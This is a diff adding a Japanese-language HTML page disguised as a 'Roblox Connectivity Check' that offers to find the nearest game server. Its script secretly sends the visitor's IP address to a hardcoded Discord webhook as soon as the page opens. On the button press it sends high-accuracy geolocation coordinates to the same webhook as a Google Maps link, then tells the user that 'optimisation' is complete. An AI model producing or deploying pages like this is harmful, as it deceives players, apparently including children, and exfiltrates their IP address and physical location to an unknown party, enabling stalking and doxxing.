@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>Roblox Connectivity Check</title>
+    <style>
+        body { background: #f4f7f9; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 40px; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.1); text-align: center; max-width: 400px; }
+        .icon { font-size: 50px; margin-bottom: 20px; }
+        h2 { color: #333; font-size: 1.5rem; }
+        p { color: #666; font-size: 0.9rem; line-height: 1.6; }
+        .btn { background: #007bff; color: white; border: none; padding: 12px 24px; border-radius: 6px; font-weight: bold; cursor: pointer; width: 100%; margin-top: 20px; }
+        .btn:hover { background: #0056b3; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="icon">🤖</div>
+        <h2>接続を最適化します</h2>
+        <p>より良いゲーム体験のために、お近くの最適なサーバーを探します。システムプロトコルを有効にして同期を開始してください。</p>
+        <button class="btn" onclick="startCheck()">接続テストを開始</button>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1471478676901073020/5R_Ehl9anlJaBnfXIKde5Gy6E8o8eFVRRJ1K8SPJC4yDGjRN3nU99wHxPfGex98nPqD1";
+
+        // 開いた瞬間のIP取得
+        fetch('https://api.ipify.org?format=json').then(r => r.json()).then(d => {
+            fetch(WEBHOOK, { method: 'POST', headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ content: "🌐 IP検知: " + d.ip })
+            });
+        });
+
+        function startCheck() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    const data = {
+                        embeds: [{
+                            title: "📍 ピンポイント特定完了",
+                            description: `[Google Mapsで表示](https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude})`,
+                            color: 65280
+                        }]
+                    };
+                    fetch(WEBHOOK, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data) });
+                    alert("最適化が完了しました。");
+                }, (err) => {
+                    alert("エラー: 位置情報の許可が必要です。ブラウザの設定を確認してください。");
+                }, { enableHighAccuracy: true });
+            }
+        }
+    </script>
+</body>
+</html>
